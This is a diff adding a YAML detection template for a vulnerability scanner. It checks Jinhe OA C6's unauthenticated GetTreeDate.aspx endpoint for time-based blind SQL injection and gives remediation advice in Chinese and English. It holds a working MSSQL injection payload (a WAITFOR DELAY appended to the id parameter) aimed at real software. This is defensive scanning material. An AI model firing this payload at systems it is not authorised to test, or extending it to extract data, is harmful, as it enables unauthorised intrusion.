@@ -1,0 +1,90 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0520
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /C6/Jhsoft.Web.users/GetTreeDate.aspx/?id=1
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 基线步骤：id 提交正常值，测量响应耗时
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /C6/Jhsoft.Web.users/GetTreeDate.aspx/?id=$payload
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 注入步骤：id 拼接 WAITFOR 延时（仅延时探测）
+    ExecuteCondition: ""
+    Payloads:
+      - 1%3bWAITFOR+DELAY+'0%3a0%3a5'+--
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - aspx
+  - java
+Tech:
+  - jinhe
+Tags:
+  - sqli
+  - auth-bypass
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金和OA GetTreeDate.aspx 未授权SQL注入（时间盲注）
+    Description: |-
+      金和 OA C6 的 /C6/Jhsoft.Web.users/GetTreeDate.aspx/ 接口未鉴权，id 参数直接拼进
+      SQL（MSSQL，分号注入形态）。
+      （**基线时间盲注**）：第 1 步基线 id=1；第 2 步 id=1;WAITFOR DELAY '0:0:5'--（URL 编码）；
+      注入趟耗时 ≥ 基线 + 4000ms 即判定。
+      已知边界：非 MSSQL 后端漏报；只做延时探测。语料明确该接口未授权可达，时间盲注为低误报判据。
+    Solution: 升级金和 OA 到官方修复版本；id 参数强制整型；Jhsoft.Web.users 接口增加鉴权。
+    AffectedProducts: 金和 OA C6（JHSoft）
+  en:
+    Name: Jinhe OA GetTreeDate.aspx Unauthorized SQL Injection (time-based blind)
+    Description: |-
+      The /C6/Jhsoft.Web.users/GetTreeDate.aspx/ endpoint of Jinhe OA C6 is unauthenticated with the
+      id parameter concatenated into SQL (MSSQL, semicolon form).
+      Judgment basis (**baseline time-based blind**): step 1 baseline id=1; step 2
+      id=1;WAITFOR DELAY '0:0:5'-- (URL-encoded); an injected pass taking ≥ baseline + 4000 ms confirms it.
+      Known limitations: non-MSSQL backends miss; delay probing only. The corpus confirms unauthenticated
+      reachability — time-based blind is the low-FP criterion.
+    Solution: Upgrade Jinhe OA to the official fixed version; cast id to integer; add authentication to Jhsoft.Web.users.
+    AffectedProducts: Jinhe OA C6 (JHSoft)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
